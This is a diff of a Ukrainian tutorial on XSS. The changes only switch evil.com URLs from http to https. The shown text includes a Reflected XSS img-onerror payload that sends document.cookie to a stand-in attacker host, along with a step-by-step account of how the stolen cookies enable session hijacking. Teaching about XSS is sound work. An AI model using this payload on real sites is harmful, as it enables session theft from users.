@@ -140,7 +140,7 @@ SVG також підтримує JavaScript, що може бути викор�
 
 
 
-Так, **`http://evil.com/steal.php?cookie=`** — це URL, на який зловмисник намагається переслати cookies жертви.
+Так, **`https://evil.com/steal.php?cookie=`** — це URL, на який зловмисник намагається переслати cookies жертви.
 
 ---
 
@@ -148,13 +148,13 @@ SVG також підтримує JavaScript, що може бути викор�
 Припустимо, що веб-додаток вразливий до **Reflected XSS**. Хакер використовує таку атаку:
 
 ```html
-<img src=x onerror=document.location='http://evil.com/steal.php?cookie='+document.cookie>
+<img src=x onerror=document.location='https://evil.com/steal.php?cookie='+document.cookie>
 ```
 📌 **Що відбувається?**
 1. Жертва відкриває шкідливий URL.
 2. Код виконується у браузері жертви.
 3. `document.cookie` зчитує всі cookies сайту.
-4. Браузер перенаправляє жертву на **`http://evil.com/steal.php?cookie=<cookies>`**.
+4. Браузер перенаправляє жертву на **`https://evil.com/steal.php?cookie=<cookies>`**.
 5. Хакер на своєму сервері **evil.com** отримує cookies і може використовувати їх для **крадіжки сеансу** жертви.
 
 ---
@@ -193,7 +193,7 @@ file_put_contents($file, $data, FILE_APPEND);
 ---
 
 ## **Висновок**
-**`http://evil.com/steal.php?cookie=`** — це лише приклад того, як хакери можуть пересилати cookies.
+**`https://evil.com/steal.php?cookie=`** — це лише приклад того, як хакери можуть пересилати cookies.
 Якщо **cookies не захищені**, зловмисник може **захопити сесію користувача** і діяти від його імені. 🚨
 
 
